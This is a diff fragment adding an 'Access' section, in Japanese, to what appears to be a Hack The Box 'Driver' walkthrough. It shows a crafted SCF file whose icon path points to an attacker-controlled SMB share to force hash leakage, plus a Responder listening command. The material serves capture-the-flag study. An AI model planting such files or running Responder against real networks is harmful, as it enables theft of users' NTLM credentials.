@@ -106,9 +106,28 @@ Host script results:
 Nmap done: 1 IP address (1 host up) scanned in 31.72 seconds
 ```
 
+## Access
+
+"SMB exploit upload"で検索すると、[SMB Share – SCF File Attacks](https://pentestlab.blog/2017/12/13/smb-share-scf-file-attacks/)というページがみつかった。
 
 
+```text
+┌──(kali㉿kali)-[~/htb/driver]
+└─$ cat hash.scf              
+[Shell]
+Command=2
+IconFile=\\10.10.14.2\share\pentestlab.ico
 
+[Taskbar]
+Command=ToggleDesktop
+
+```
+[responder](https://github.com/SpiderLabs/Responder)は、
+
+```text
+$ responder --lm -v -I tun0
+
+```
 
 
 ### SMBに繋いでみる。
